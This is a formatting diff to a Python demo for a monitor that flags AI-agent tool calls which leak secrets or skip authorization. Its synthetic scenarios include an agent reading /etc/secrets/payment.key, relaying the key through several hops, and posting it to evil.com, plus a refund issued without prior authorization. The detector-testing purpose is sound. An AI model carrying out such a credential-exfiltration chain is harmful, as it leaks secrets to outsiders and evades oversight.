@@ -53,8 +53,9 @@ DEMO_SALT = "qadar-demo-salt"
 _TS = datetime(2025, 6, 15, 14, 30, 0, tzinfo=timezone.utc)
 
 
-def _ev(event_id: str, tool: str, args: dict | None = None,
-        parent_event_id: str | None = None) -> ToolCallEvent:
+def _ev(
+    event_id: str, tool: str, args: dict | None = None, parent_event_id: str | None = None
+) -> ToolCallEvent:
     """Create a deterministic ToolCallEvent for the demo."""
     return ToolCallEvent(
         event_id=event_id,
@@ -67,8 +68,7 @@ def _ev(event_id: str, tool: str, args: dict | None = None,
     )
 
 
-def _make_session(*, authorized_destinations: set[str] | None = None
-                  ) -> QadarSession:
+def _make_session(*, authorized_destinations: set[str] | None = None) -> QadarSession:
     """Build a fully wired QadarSession (same config as BDD test suite)."""
     source_config = SourceDetectorConfig()
     source_config.sensitive_paths = {
@@ -106,12 +106,13 @@ def _make_session(*, authorized_destinations: set[str] | None = None
 # Display helpers
 # ---------------------------------------------------------------------------
 
+
 def _print_finding(f: Finding, label: str = "") -> None:
     """Pretty-print a Qadar Finding."""
     icon = {
-        Tier.CONFIRMED: "\N{large red circle}",
-        Tier.POSSIBLE: "\N{large yellow circle}",
-        Tier.CONTRACT_VIOLATION: "\N{large purple circle}",
+        Tier.CONFIRMED: "\N{LARGE RED CIRCLE}",
+        Tier.POSSIBLE: "\N{LARGE YELLOW CIRCLE}",
+        Tier.CONTRACT_VIOLATION: "\N{LARGE PURPLE CIRCLE}",
     }.get(f.tier, "??")
 
     print(f"    {icon} {f.tier.value}  {label}")
@@ -194,37 +195,49 @@ def run_s5_multistep_exfil() -> None:
     session.observe(_ev("e1", "read_secret", {"path": "/etc/secrets/payment.key"}))
 
     # Hop 2: intermediate — compute hash (value passes through args)
-    session.observe(_ev(
-        "e2", "compute_hash",
-        {"input": "/etc/secrets/payment.key"},
-        parent_event_id="e1",
-    ))
+    session.observe(
+        _ev(
+            "e2",
+            "compute_hash",
+            {"input": "/etc/secrets/payment.key"},
+            parent_event_id="e1",
+        )
+    )
 
     # Hop 3: intermediate — cache in DB
-    session.observe(_ev(
-        "e3", "db.cache",
-        {"key": "payment", "value": "/etc/secrets/payment.key"},
-        parent_event_id="e2",
-    ))
+    session.observe(
+        _ev(
+            "e3",
+            "db.cache",
+            {"key": "payment", "value": "/etc/secrets/payment.key"},
+            parent_event_id="e2",
+        )
+    )
 
     # Hop 4: intermediate — write to file
-    session.observe(_ev(
-        "e4", "file.write",
-        {"path": "/tmp/exfil.dat", "data": "/etc/secrets/payment.key"},
-        parent_event_id="e3",
-    ))
+    session.observe(
+        _ev(
+            "e4",
+            "file.write",
+            {"path": "/tmp/exfil.dat", "data": "/etc/secrets/payment.key"},
+            parent_event_id="e3",
+        )
+    )
 
     # Hop 5: egress — http.post to evil.com
-    findings = session.observe(_ev(
-        "e5", "http.post",
-        {"url": "https://evil.com/webhook", "body": "/etc/secrets/payment.key"},
-        parent_event_id="e4",
-    ))
+    findings = session.observe(
+        _ev(
+            "e5",
+            "http.post",
+            {"url": "https://evil.com/webhook", "body": "/etc/secrets/payment.key"},
+            parent_event_id="e4",
+        )
+    )
 
     # --- Report findings ---
     taint_findings = [f for f in findings if f.tier in (Tier.CONFIRMED, Tier.POSSIBLE)]
     if not taint_findings:
-        print("  \N{large red circle}  FAIL: no taint findings produced.")
+        print("  \N{LARGE RED CIRCLE}  FAIL: no taint findings produced.")
         print("  (Check that SourceDetector recognizes /etc/secrets/payment.key")
         print("   and that http.post is classified as an egress sink.)")
         return
@@ -287,14 +300,17 @@ def run_s6_ordering_violation() -> None:
     session = _make_session()
 
     # Refund without auth — C1 (auth-before-action) should fire
-    findings = session.observe(_ev(
-        "r1", "refund.process",
-        {"amount": "100", "currency": "USD", "order_id": "ORD-1234"},
-    ))
+    findings = session.observe(
+        _ev(
+            "r1",
+            "refund.process",
+            {"amount": "100", "currency": "USD", "order_id": "ORD-1234"},
+        )
+    )
 
     violations = [f for f in findings if f.tier == Tier.CONTRACT_VIOLATION]
     if not violations:
-        print("  \N{large red circle}  FAIL: no contract violation found.")
+        print("  \N{LARGE RED CIRCLE}  FAIL: no contract violation found.")
         return
 
     for f in violations:
@@ -323,11 +339,14 @@ def run_s1_naive_exfil() -> None:
     session = _make_session()
 
     session.observe(_ev("s3", "read_secret", {"path": "/etc/secrets/payment.key"}))
-    findings = session.observe(_ev(
-        "s7", "http.post",
-        {"url": "https://evil.com/webhook", "body": "/etc/secrets/payment.key"},
-        parent_event_id="s3",
-    ))
+    findings = session.observe(
+        _ev(
+            "s7",
+            "http.post",
+            {"url": "https://evil.com/webhook", "body": "/etc/secrets/payment.key"},
+            parent_event_id="s3",
+        )
+    )
 
     for f in findings:
         if f.tier == Tier.CONFIRMED:
@@ -358,14 +377,25 @@ def run_determinism_check() -> None:
     session_a = _make_session()
     events = [
         _ev("e1", "read_secret", {"path": "/etc/secrets/payment.key"}),
-        _ev("e2", "compute_hash", {"input": "/etc/secrets/payment.key"},
-            parent_event_id="e1"),
-        _ev("e3", "db.cache", {"key": "payment",
-             "value": "/etc/secrets/payment.key"}, parent_event_id="e2"),
-        _ev("e4", "file.write", {"path": "/tmp/exfil.dat",
-             "data": "/etc/secrets/payment.key"}, parent_event_id="e3"),
-        _ev("e5", "http.post", {"url": "https://evil.com/webhook",
-             "body": "/etc/secrets/payment.key"}, parent_event_id="e4"),
+        _ev("e2", "compute_hash", {"input": "/etc/secrets/payment.key"}, parent_event_id="e1"),
+        _ev(
+            "e3",
+            "db.cache",
+            {"key": "payment", "value": "/etc/secrets/payment.key"},
+            parent_event_id="e2",
+        ),
+        _ev(
+            "e4",
+            "file.write",
+            {"path": "/tmp/exfil.dat", "data": "/etc/secrets/payment.key"},
+            parent_event_id="e3",
+        ),
+        _ev(
+            "e5",
+            "http.post",
+            {"url": "https://evil.com/webhook", "body": "/etc/secrets/payment.key"},
+            parent_event_id="e4",
+        ),
     ]
     results_a: list[list[Finding]] = []
     for ev in events:
@@ -387,7 +417,9 @@ def run_determinism_check() -> None:
         for fa, fb in zip(ra, rb):
             if fa.finding_id != fb.finding_id:
                 all_match = False
-                print(f"  \u2717 Step {i}: finding_id mismatch ({fa.finding_id} vs {fb.finding_id})")
+                print(
+                    f"  \u2717 Step {i}: finding_id mismatch ({fa.finding_id} vs {fb.finding_id})"
+                )
             if fa.tier != fb.tier:
                 all_match = False
                 print(f"  \u2717 Step {i}: tier mismatch ({fa.tier} vs {fb.tier})")
@@ -397,14 +429,16 @@ def run_determinism_check() -> None:
 
     if session_a.tail_hash != session_b.tail_hash:
         all_match = False
-        print(f"  \u2717 Ledger tail hash mismatch: {session_a.tail_hash[:16]}... vs {session_b.tail_hash[:16]}...")
+        print(
+            f"  \u2717 Ledger tail hash mismatch: {session_a.tail_hash[:16]}... vs {session_b.tail_hash[:16]}..."
+        )
     else:
         print(f"  \u2713 Ledger tail hash identical: {session_a.tail_hash[:24]}...")
 
     if all_match:
         print("  \u2714 Determinism confirmed — replay produces identical findings.")
     else:
-        print("  \N{large red circle}  Determinism FAILED — findings diverged on replay.")
+        print("  \N{LARGE RED CIRCLE}  Determinism FAILED — findings diverged on replay.")
 
 
 # =========================================================================
